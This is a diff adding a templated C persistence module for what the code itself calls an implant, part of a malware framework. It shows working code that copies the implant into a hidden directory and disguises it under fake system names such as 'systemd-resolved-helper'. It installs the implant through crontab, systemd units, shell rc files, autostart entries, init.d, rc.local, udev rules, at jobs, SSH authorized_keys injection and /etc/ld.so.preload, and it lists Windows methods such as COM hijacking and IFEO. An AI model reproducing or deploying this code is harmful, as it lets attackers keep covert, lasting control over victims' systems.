+    run_hidden(cmd);
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /SetMinRetryDelay \"%s\" 60", name);
+    run_hidden(cmd);
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /SetNoProgressTimeout \"%s\" 0", name);
+    run_hidden(cmd);
+
+    snprintf(cmd, sizeof(cmd),
+        "bitsadmin /resume \"%s\"", name);
+    r = run_hidden(cmd);
+
+    return r == 0 ? 0 : -1;
+}
+{% endif %}
+
+#endif
+
+#ifndef _WIN32
+
+static char linux_stable_path[512] = {0};
+
+static int linux_ensure_stable_copy(void) {
+    if (linux_stable_path[0]) return 0;
+
+    const char *home = getenv("HOME");
+    if (!home) {
+        struct passwd *pw = getpwuid(getuid());
+        if (pw) home = pw->pw_dir;
+    }
+    if (!home) return -1;
+
+    char dir[512];
+    /* create full directory chain — mkdir doesn't create intermediate dirs */
+    snprintf(dir, sizeof(dir), "%s/.local", home);
+    mkdir(dir, 0755);
+    snprintf(dir, sizeof(dir), "%s/.local/share", home);
+    mkdir(dir, 0755);
+    snprintf(dir, sizeof(dir), "%s/.local/share/.update", home);
+    mkdir(dir, 0700);
+
+    char dest[512];
+    snprintf(dest, sizeof(dest), "%s/{{ mod.exe_name | default('dbus-notifier') }}", dir);
+
+    char self[512] = {0};
+    ssize_t n = readlink("/proc/self/exe", self, sizeof(self) - 1);
+    if (n <= 0) return -1;
+    self[n] = '\0';
+
+    if (strcmp(self, dest) == 0) {
+        strncpy(linux_stable_path, dest, sizeof(linux_stable_path) - 1);
+        return 0;
+    }
+
+    FILE *src = fopen(self, "rb");
+    if (!src) return -1;
+    FILE *dst = fopen(dest, "wb");
+    if (!dst) { fclose(src); return -1; }
+    char cpbuf[8192];
+    size_t nr;
+    while ((nr = fread(cpbuf, 1, sizeof(cpbuf), src)) > 0)
+        fwrite(cpbuf, 1, nr, dst);
+    fclose(src);
+    fclose(dst);
+    chmod(dest, 0755);
+
+    strncpy(linux_stable_path, dest, sizeof(linux_stable_path) - 1);
+    return 0;
+}
+
+{% if "crontab" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+static int persist_crontab(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "export PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin; "
+        "(crontab -l 2>/dev/null | grep -v '%s'; "
+        "echo '*/{{ mod.cron_interval | default(5) }} * * * * %s') | crontab -",
+        linux_stable_path, linux_stable_path);
+    return system(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "systemd_user" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+static int persist_systemd_user(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+
+    char svc_dir[512];
+    snprintf(svc_dir, sizeof(svc_dir), "%s/.config/systemd/user", home);
+    {
+        char tmp[512];
+        snprintf(tmp, sizeof(tmp), "%s/.config", home); mkdir(tmp, 0755);
+        snprintf(tmp, sizeof(tmp), "%s/.config/systemd", home); mkdir(tmp, 0755);
+        mkdir(svc_dir, 0755);
+    }
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-resolved-helper') }}";
+    char svc_path[600];
+    snprintf(svc_path, sizeof(svc_path), "%s/%s.service", svc_dir, svc);
+
+    FILE *f = fopen(svc_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description={{ mod.linux_service_desc | default('Network Name Resolution Helper') }}\n"
+        "After=network.target\n\n"
+        "[Service]\n"
+        "Type=simple\n"
+        "ExecStart=%s\n"
+        "Restart=always\n"
+        "RestartSec=60\n"
+        "StandardOutput=null\n"
+        "StandardError=null\n"
+        "KillMode=process\n\n"
+        "[Install]\n"
+        "WantedBy=default.target\n",
+        linux_stable_path);
+    fclose(f);
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "systemctl --user daemon-reload 2>/dev/null; "
+        "systemctl --user enable %s 2>/dev/null; "
+        "systemctl --user start %s 2>/dev/null",
+        svc, svc);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+{% if "systemd_timer" in mod.linux_methods | default([]) %}
+static int persist_systemd_timer(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+
+    char svc_dir[512];
+    snprintf(svc_dir, sizeof(svc_dir), "%s/.config/systemd/user", home);
+    {
+        char tmp[512];
+        snprintf(tmp, sizeof(tmp), "%s/.config", home); mkdir(tmp, 0755);
+        snprintf(tmp, sizeof(tmp), "%s/.config/systemd", home); mkdir(tmp, 0755);
+        mkdir(svc_dir, 0755);
+    }
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-resolved-helper') }}";
+    const char *desc = "{{ mod.linux_service_desc | default('Network Name Resolution Helper') }}";
+
+    /* write .service (oneshot — timer re-runs it) */
+    char svc_path[600];
+    snprintf(svc_path, sizeof(svc_path), "%s/%s.service", svc_dir, svc);
+    FILE *f = fopen(svc_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description=%s\n"
+        "After=network.target\n\n"
+        "[Service]\n"
+        "Type=simple\n"
+        "ExecStart=%s\n"
+        "StandardOutput=null\n"
+        "StandardError=null\n"
+        "KillMode=process\n",
+        desc, linux_stable_path);
+    fclose(f);
+
+    /* write .timer */
+    char tmr_path[600];
+    snprintf(tmr_path, sizeof(tmr_path), "%s/%s.timer", svc_dir, svc);
+    f = fopen(tmr_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description=%s Timer\n\n"
+        "[Timer]\n"
+        "OnBootSec=1min\n"
+        "OnUnitActiveSec={{ mod.linux_timer_interval | default(5) }}min\n"
+        "Unit=%s.service\n"
+        "Persistent=true\n\n"
+        "[Install]\n"
+        "WantedBy=timers.target\n",
+        desc, svc);
+    fclose(f);
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "systemctl --user daemon-reload 2>/dev/null; "
+        "systemctl --user enable %s.timer 2>/dev/null; "
+        "systemctl --user start %s.timer 2>/dev/null",
+        svc, svc);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+{% if "systemd_socket" in mod.linux_methods | default([]) %}
+static int persist_systemd_socket(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+
+    char svc_dir[512];
+    snprintf(svc_dir, sizeof(svc_dir), "%s/.config/systemd/user", home);
+    {
+        char tmp[512];
+        snprintf(tmp, sizeof(tmp), "%s/.config", home); mkdir(tmp, 0755);
+        snprintf(tmp, sizeof(tmp), "%s/.config/systemd", home); mkdir(tmp, 0755);
+        mkdir(svc_dir, 0755);
+    }
+
+    const char *svc  = "{{ mod.linux_service_name | default('systemd-resolved-helper') }}";
+    const char *desc = "{{ mod.linux_service_desc | default('Network Name Resolution Helper') }}";
+    int port = {{ mod.linux_socket_port | default(49217) }};
+
+    /* .service — activated by the socket; implant ignores the inherited fd */
+    char svc_path[600];
+    snprintf(svc_path, sizeof(svc_path), "%s/%s.service", svc_dir, svc);
+    FILE *f = fopen(svc_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description=%s\n"
+        "After=network.target\n\n"
+        "[Service]\n"
+        "Type=simple\n"
+        "ExecStart=%s\n"
+        "StandardInput=null\n"
+        "StandardOutput=null\n"
+        "StandardError=null\n"
+        "KillMode=process\n",
+        desc, linux_stable_path);
+    fclose(f);
+
+    /* .socket — listens on loopback; any connection wakes the service */
+    char sock_path[600];
+    snprintf(sock_path, sizeof(sock_path), "%s/%s.socket", svc_dir, svc);
+    f = fopen(sock_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description=%s Socket\n\n"
+        "[Socket]\n"
+        "ListenStream=127.0.0.1:%d\n"
+        "Accept=no\n"
+        "SocketMode=0600\n\n"
+        "[Install]\n"
+        "WantedBy=sockets.target\n",
+        desc, port);
+    fclose(f);
+
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "systemctl --user daemon-reload 2>/dev/null; "
+        "systemctl --user enable %s.socket 2>/dev/null; "
+        "systemctl --user start %s.socket 2>/dev/null",
+        svc, svc);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+{% if "systemd_transient" in mod.linux_methods | default([]) %}
+static int persist_systemd_transient(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *svc  = "{{ mod.linux_service_name | default('systemd-resolved-helper') }}";
+    const char *desc = "{{ mod.linux_service_desc | default('Network Name Resolution Helper') }}";
+
+    char cmd[1024];
+    /* creates a transient service unit; no file written to disk */
+    snprintf(cmd, sizeof(cmd),
+        "systemd-run --user --unit='%s' --description='%s' "
+        "--no-block '%s' >/dev/null 2>&1",
+        svc, desc, linux_stable_path);
+    return system(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "bashrc" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+static int persist_bashrc(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+
+    const char *rcfiles[] = { ".bashrc", ".profile", NULL };
+    int ok = 0;
+    for (int i = 0; rcfiles[i]; i++) {
+        char path[512];
+        snprintf(path, sizeof(path), "%s/%s", home, rcfiles[i]);
+
+        FILE *check = fopen(path, "r");
+        if (check) {
+            char line[1024];
+            int found = 0;
+            while (fgets(line, sizeof(line), check)) {
+                if (strstr(line, linux_stable_path)) { found = 1; break; }
+            }
+            fclose(check);
+            if (found) { ok++; continue; }
+        }
+
+        FILE *f = fopen(path, "a");
+        if (!f) continue;
+        fprintf(f, "\n(pgrep -f '%s' >/dev/null 2>&1 || nohup %s >/dev/null 2>&1 &)\n", linux_stable_path, linux_stable_path);
+        fclose(f);
+        ok++;
+    }
+    return ok > 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "xdg_autostart" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+static int persist_xdg_autostart(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) return -1;
+
+    char as_dir[512];
+    snprintf(as_dir, sizeof(as_dir), "%s/.config/autostart", home);
+    {
+        char tmp[512];
+        snprintf(tmp, sizeof(tmp), "%s/.config", home);
+        mkdir(tmp, 0755);
+        mkdir(as_dir, 0755);
+    }
+
+    char desktop_path[512];
+    snprintf(desktop_path, sizeof(desktop_path),
+             "%s/{{ mod.desktop_name | default('dbus-notifier') }}.desktop", as_dir);
+
+    FILE *f = fopen(desktop_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Desktop Entry]\n"
+        "Type=Application\n"
+        "Name=D-Bus Notifier\n"
+        "Exec=%s\n"
+        "Hidden=false\n"
+        "NoDisplay=true\n"
+        "X-GNOME-Autostart-enabled=true\n",
+        linux_stable_path);
+    fclose(f);
+    return 0;
+}
+{% endif %}
+
+{% if "shell_rcs" in mod.linux_methods | default([]) %}
+static int persist_shell_rcs(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) { struct passwd *pw2 = getpwuid(getuid()); if (pw2) home = pw2->pw_dir; }
+    if (!home) return -1;
+
+    /* POSIX-compatible RC files */
+    static const char *rcs[] = { ".zshrc", ".kshrc", ".cshrc", ".login", NULL };
+    int ok = 0;
+    for (int i = 0; rcs[i]; i++) {
+        char path[512];
+        snprintf(path, sizeof(path), "%s/%s", home, rcs[i]);
+        FILE *cf = fopen(path, "r");
+        if (cf) {
+            char line[512]; int found = 0;
+            while (fgets(line, sizeof(line), cf))
+                if (strstr(line, linux_stable_path)) { found = 1; break; }
+            fclose(cf);
+            if (found) { ok++; continue; }
+        }
+        FILE *f = fopen(path, "a");
+        if (!f) continue;
+        fprintf(f, "\n(pgrep -f '%s' >/dev/null 2>&1 || nohup '%s' >/dev/null 2>&1 &)\n",
+                linux_stable_path, linux_stable_path);
+        fclose(f);
+        ok++;
+    }
+
+    /* fish shell — uses same nohup syntax, no || but valid fish background job */
+    char fish_dir[512];
+    snprintf(fish_dir, sizeof(fish_dir), "%s/.config/fish", home);
+    struct stat fsst;
+    if (stat(fish_dir, &fsst) == 0 && S_ISDIR(fsst.st_mode)) {
+        char fish_cfg[512];
+        snprintf(fish_cfg, sizeof(fish_cfg), "%s/config.fish", fish_dir);
+        FILE *cf = fopen(fish_cfg, "r");
+        int found = 0;
+        if (cf) {
+            char line[512];
+            while (fgets(line, sizeof(line), cf))
+                if (strstr(line, linux_stable_path)) { found = 1; break; }
+            fclose(cf);
+        }
+        if (!found) {
+            FILE *f = fopen(fish_cfg, "a");
+            if (f) {
+                fprintf(f, "\npgrep -qf '%s' 2>/dev/null; or nohup '%s' >/dev/null 2>&1 &\n",
+                        linux_stable_path, linux_stable_path);
+                fclose(f);
+                ok++;
+            }
+        } else { ok++; }
+    }
+
+    return ok > 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "systemd_system" in mod.linux_methods | default([]) %}
+static int persist_systemd_system(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-helper') }}";
+    char svc_path[256];
+    snprintf(svc_path, sizeof(svc_path), "/etc/systemd/system/%s.service", svc);
+
+    FILE *f = fopen(svc_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "[Unit]\n"
+        "Description={{ mod.linux_service_desc | default('Network Name Resolution Helper') }}\n"
+        "After=network.target\n\n"
+        "[Service]\n"
+        "Type=simple\n"
+        "ExecStart=%s\n"
+        "Restart=always\n"
+        "RestartSec=60\n"
+        "StandardOutput=null\n"
+        "StandardError=null\n"
+        "KillMode=process\n\n"
+        "[Install]\n"
+        "WantedBy=multi-user.target\n",
+        linux_stable_path);
+    fclose(f);
+
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd),
+        "systemctl daemon-reload 2>/dev/null; "
+        "systemctl enable %s 2>/dev/null; "
+        "systemctl start %s 2>/dev/null",
+        svc, svc);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+{% if "init_d" in mod.linux_methods | default([]) %}
+static int persist_init_d(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-helper') }}";
+    char init_path[256];
+    snprintf(init_path, sizeof(init_path), "/etc/init.d/%s", svc);
+
+    FILE *f = fopen(init_path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "#!/bin/sh\n"
+        "### BEGIN INIT INFO\n"
+        "# Provides:          %s\n"
+        "# Required-Start:    $network\n"
+        "# Required-Stop:     $network\n"
+        "# Default-Start:     2 3 4 5\n"
+        "# Default-Stop:      0 1 6\n"
+        "# Short-Description: System helper\n"
+        "### END INIT INFO\n"
+        "case \"$1\" in\n"
+        "  start) nohup '%s' >/dev/null 2>&1 & ;;\n"
+        "  stop)  pkill -f '%s' 2>/dev/null ;;\n"
+        "  restart) $0 stop; sleep 1; $0 start ;;\n"
+        "  *) echo \"Usage: $0 {start|stop|restart}\"; exit 1 ;;\n"
+        "esac\nexit 0\n",
+        svc, linux_stable_path, linux_stable_path);
+    fclose(f);
+    chmod(init_path, 0755);
+
+    /* enable on Debian/Ubuntu or RHEL/CentOS */
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd),
+        "update-rc.d '%s' defaults 2>/dev/null || chkconfig --add '%s' 2>/dev/null",
+        svc, svc);
+    system(cmd);
+    return 0;
+}
+{% endif %}
+
+{% if "rc_local" in mod.linux_methods | default([]) %}
+static int persist_rc_local(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    FILE *cf = fopen("/etc/rc.local", "r");
+    if (cf) {
+        char line[512]; int found = 0;
+        while (fgets(line, sizeof(line), cf))
+            if (strstr(line, linux_stable_path)) { found = 1; break; }
+        fclose(cf);
+        if (found) return 0;
+    }
+
+    /* remove existing 'exit' lines, append our line + fresh exit 0 */
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+        "{ test -f /etc/rc.local || printf '#!/bin/sh\\n' > /etc/rc.local; } && "
+        "grep -v '^exit' /etc/rc.local > /tmp/.rl.tmp 2>/dev/null && "
+        "printf \"nohup '%s' >/dev/null 2>&1 &\\nexit 0\\n\" >> /tmp/.rl.tmp && "
+        "mv /tmp/.rl.tmp /etc/rc.local && chmod +x /etc/rc.local",
+        linux_stable_path);
+    return system(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "profile_d" in mod.linux_methods | default([]) %}
+static int persist_profile_d(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-helper') }}";
+    char path[256];
+    snprintf(path, sizeof(path), "/etc/profile.d/%s.sh", svc);
+
+    FILE *cf = fopen(path, "r");
+    if (cf) {
+        char line[512]; int found = 0;
+        while (fgets(line, sizeof(line), cf))
+            if (strstr(line, linux_stable_path)) { found = 1; break; }
+        fclose(cf);
+        if (found) return 0;
+    }
+
+    FILE *f = fopen(path, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "#!/bin/sh\n"
+        "(pgrep -f '%s' >/dev/null 2>&1 || nohup '%s' >/dev/null 2>&1 &)\n",
+        linux_stable_path, linux_stable_path);
+    fclose(f);
+    chmod(path, 0755);
+    return 0;
+}
+{% endif %}
+
+{% if "udev_rule" in mod.linux_methods | default([]) %}
+static int persist_udev_rule(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *svc = "{{ mod.linux_service_name | default('systemd-helper') }}";
+    char rule_path[256];
+    snprintf(rule_path, sizeof(rule_path), "/etc/udev/rules.d/99-%s.rules", svc);
+
+    FILE *f = fopen(rule_path, "w");
+    if (!f) return -1;
+    /* trigger on any USB device insertion */
+    fprintf(f,
+        "SUBSYSTEM==\"usb\", ACTION==\"add\", RUN+=\"/bin/sh -c 'pgrep -f %s >/dev/null 2>&1 || nohup %s >/dev/null 2>&1 &'\"\n",
+        linux_stable_path, linux_stable_path);
+    fclose(f);
+
+    system("udevadm control --reload-rules 2>/dev/null");
+    return 0;
+}
+{% endif %}
+
+{% if "at_job" in mod.linux_methods | default([]) %}
+static int persist_at_job(void) {
+    if (linux_ensure_stable_copy() != 0) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) { struct passwd *pw2 = getpwuid(getuid()); if (pw2) home = pw2->pw_dir; }
+    if (!home) return -1;
+
+    /* self-rescheduling runner script */
+    char runner[512];
+    snprintf(runner, sizeof(runner), "%s/.local/share/.update/.sched", home);
+
+    FILE *f = fopen(runner, "w");
+    if (!f) return -1;
+    fprintf(f,
+        "#!/bin/sh\n"
+        "pgrep -f '%s' >/dev/null 2>&1 || nohup '%s' >/dev/null 2>&1 &\n"
+        "echo sh '%s' | at 'now + 30 minutes' >/dev/null 2>&1\n",
+        linux_stable_path, linux_stable_path, runner);
+    fclose(f);
+    chmod(runner, 0700);
+
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd), "echo sh '%s' | at 'now + 1 minute' >/dev/null 2>&1", runner);
+    return system(cmd) == 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if "authorized_keys" in mod.linux_methods | default([]) %}
+static int persist_authorized_keys(void) {
+    static const char *pubkey = "{{ mod.ssh_pubkey | default('') }}";
+    if (!pubkey[0]) return -1;
+
+    const char *home = getenv("HOME");
+    if (!home) { struct passwd *pw2 = getpwuid(getuid()); if (pw2) home = pw2->pw_dir; }
+    if (!home) return -1;
+
+    char ssh_dir[512], ak_path[512];
+    snprintf(ssh_dir, sizeof(ssh_dir), "%s/.ssh", home);
+    snprintf(ak_path,  sizeof(ak_path),  "%s/.ssh/authorized_keys", home);
+
+    mkdir(ssh_dir, 0700);
+
+    /* check if key already present */
+    FILE *cf = fopen(ak_path, "r");
+    if (cf) {
+        char line[2048]; int found = 0;
+        while (fgets(line, sizeof(line), cf))
+            if (strstr(line, pubkey)) { found = 1; break; }
+        fclose(cf);
+        if (found) return 0;
+    }
+
+    FILE *f = fopen(ak_path, "a");
+    if (!f) return -1;
+    fprintf(f, "\n%s\n", pubkey);
+    fclose(f);
+    chmod(ak_path, 0600);
+    return 0;
+}
+{% endif %}
+
+#endif
+
+{% if "ld_preload" in mod.linux_methods | default([]) %}
+#include "preload_blob.h"
+
+/* Install through the dynamic loader: keep a copy of the implant and the
+   preload stub in a hidden library directory, then list the stub in
+   /etc/ld.so.preload. Every new process maps the stub, and its constructor
+   starts the implant once per rate-limit window. Needs root. */
+static int persist_ld_preload(void) {
+    const char *dir   = "{{ config.preload_dir }}";
+    const char *bin   = "{{ config.preload_implant_path }}";
+    const char *so    = "{{ config.preload_so_path }}";
+
+    if (mkdir(dir, 0755) != 0 && errno != EEXIST) return -1;
+
+    /* Copy ourselves, so the implant survives the dropper. Read /proc/self/exe
+       itself, not the path it links to: after the memfd relaunch that path is
+       "memfd:<name> (deleted)" and has nothing on disk, but the link is still
+       the running image and copies fine. */
+    char self[512];
+    ssize_t n = readlink("/proc/self/exe", self, sizeof(self) - 1);
+    if (n <= 0) return -1;
+    self[n] = '\0';
+    if (strcmp(self, bin) != 0) {
+        FILE *in = fopen("/proc/self/exe", "rb");
+        if (!in) return -1;
+        FILE *out = fopen(bin, "wb");
+        if (!out) { fclose(in); return -1; }
+        char buf[65536];
+        size_t r;
+        while ((r = fread(buf, 1, sizeof(buf), in)) > 0) fwrite(buf, 1, r, out);
+        fclose(in);
+        fclose(out);
+        chmod(bin, 0755);
+    }
+
+    FILE *sf = fopen(so, "wb");
+    if (!sf) return -1;
+    fwrite(preload_so_data, 1, preload_so_len, sf);
+    fclose(sf);
+    chmod(so, 0644);
+
+    /* add the path once */
+    FILE *pf = fopen("/etc/ld.so.preload", "r");
+    if (pf) {
+        char line[512];
+        int present = 0;
+        while (fgets(line, sizeof(line), pf)) {
+            if (strstr(line, so)) { present = 1; break; }
+        }
+        fclose(pf);
+        if (present) return 0;
+    }
+    pf = fopen("/etc/ld.so.preload", "a");
+    if (!pf) return -1;
+    fprintf(pf, "%s\n", so);
+    fclose(pf);
+    return 0;
+}
+{% endif %}
+
+int mod_persistence_install(void) {
+#ifdef _WIN32
+    int ok = 0;
+{% if "windows_load" in mod.methods or mod.methods is not defined %}
+    if (persist_windows_load() == 0) ok++;
+{% endif %}
+{% if "screensaver" in mod.methods %}
+    if (persist_screensaver() == 0) ok++;
+{% endif %}
+{% if "logon_script" in mod.methods %}
+    if (persist_logon_script() == 0) ok++;
+{% endif %}
+{% if "default_file_assoc" in mod.methods %}
+    if (persist_file_assoc() == 0) ok++;
+{% endif %}
+{% if "silent_exit" in mod.methods %}
+    if (persist_silent_exit() == 0) ok++;
+{% endif %}
+{% if "winlogon_notify" in mod.methods %}
+    if (persist_userinit() == 0) ok++;
+{% endif %}
+{% if "scheduled_task" in mod.methods %}
+    if (persist_schtask() == 0) ok++;
+{% endif %}
+{% if "startup_folder" in mod.methods %}
+    if (persist_startup() == 0) ok++;
+{% endif %}
+{% if "wmi_event" in mod.methods %}
+    if (persist_wmi() == 0) ok++;
+{% endif %}
+{% if "service" in mod.methods %}
+    if (persist_service() == 0) ok++;
+{% endif %}
+{% if "com_hijack" in mod.methods %}
+    if (persist_com_hijack() == 0) ok++;
+{% endif %}
+{% if "print_monitor" in mod.methods %}
+    if (persist_print_monitor() == 0) ok++;
+{% endif %}
+{% if "ifeo" in mod.methods %}
+    if (persist_ifeo() == 0) ok++;
+{% endif %}
+{% if "appinit_dlls" in mod.methods %}
+    if (persist_appinit() == 0) ok++;
+{% endif %}
+{% if "netsh_helper" in mod.methods %}
+    if (persist_netsh() == 0) ok++;
+{% endif %}
+{% if "bits_persist" in mod.methods %}
+    if (persist_bits() == 0) ok++;
+{% endif %}
+    return ok > 0 ? 0 : -1;
+#else
+    int ok = 0;
+{% if "crontab" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+    if (persist_crontab() == 0) ok++;
+{% endif %}
+{% if "systemd_user" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+    if (persist_systemd_user() == 0) ok++;
+{% endif %}
+{% if "systemd_timer" in mod.linux_methods | default([]) %}
+    if (persist_systemd_timer() == 0) ok++;
+{% endif %}
+{% if "systemd_socket" in mod.linux_methods | default([]) %}
+    if (persist_systemd_socket() == 0) ok++;
+{% endif %}
+{% if "systemd_transient" in mod.linux_methods | default([]) %}
+    if (persist_systemd_transient() == 0) ok++;
+{% endif %}
+{% if "bashrc" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+    if (persist_bashrc() == 0) ok++;
+{% endif %}
+{% if "xdg_autostart" in mod.linux_methods | default(["crontab", "bashrc", "xdg_autostart"]) %}
+    if (persist_xdg_autostart() == 0) ok++;
+{% endif %}
+{% if "shell_rcs" in mod.linux_methods | default([]) %}
+    if (persist_shell_rcs() == 0) ok++;
+{% endif %}
+{% if "systemd_system" in mod.linux_methods | default([]) %}
+    if (persist_systemd_system() == 0) ok++;
+{% endif %}
+{% if "init_d" in mod.linux_methods | default([]) %}
+    if (persist_init_d() == 0) ok++;
+{% endif %}
+{% if "rc_local" in mod.linux_methods | default([]) %}
+    if (persist_rc_local() == 0) ok++;
+{% endif %}
+{% if "profile_d" in mod.linux_methods | default([]) %}
+    if (persist_profile_d() == 0) ok++;
+{% endif %}
+{% if "udev_rule" in mod.linux_methods | default([]) %}
+    if (persist_udev_rule() == 0) ok++;
+{% endif %}
+{% if "at_job" in mod.linux_methods | default([]) %}
+    if (persist_at_job() == 0) ok++;
+{% endif %}
+{% if "authorized_keys" in mod.linux_methods | default([]) %}
+    if (persist_authorized_keys() == 0) ok++;
+{% endif %}
+{% if "ld_preload" in mod.linux_methods | default([]) %}
+    if (persist_ld_preload() == 0) ok++;
+{% endif %}
+    return ok > 0 ? 0 : -1;
+#endif
+}
+
+/* Force all enabled persistence methods to point at new_path.
+   Called by the watchdog after respawning the implant at a new location.
+   Only the methods compiled in (via Jinja2 conditionals above) are updated. */
+void mod_persistence_update_stable_path(const char *new_path) {
+    if (!new_path || !new_path[0]) return;
+#ifdef _WIN32
+    strncpy(stable_path, new_path, MAX_PATH - 1);
+    stable_path[MAX_PATH - 1] = '\0';
+    launcher_path[0] = '\0'; /* force VBS launcher to regenerate with new stable_path */
+    mod_persistence_install();
+#else
+    strncpy(linux_stable_path, new_path, sizeof(linux_stable_path) - 1);
+    linux_stable_path[sizeof(linux_stable_path) - 1] = '\0';
+    mod_persistence_install();
+#endif
+}
+
+int mod_persistence_tick(const char *host, int port) {
+    (void)host; (void)port;
+    static int check_counter = 0;
+    if (++check_counter % {{ mod.recheck_interval | default(60) }} == 0) {
+        mod_persistence_install();
+    }
+    return 0;
+}
+
+int mod_persistence_trigger(const char *host, int port) {
+    (void)host; (void)port;
+    return mod_persistence_install();
+}
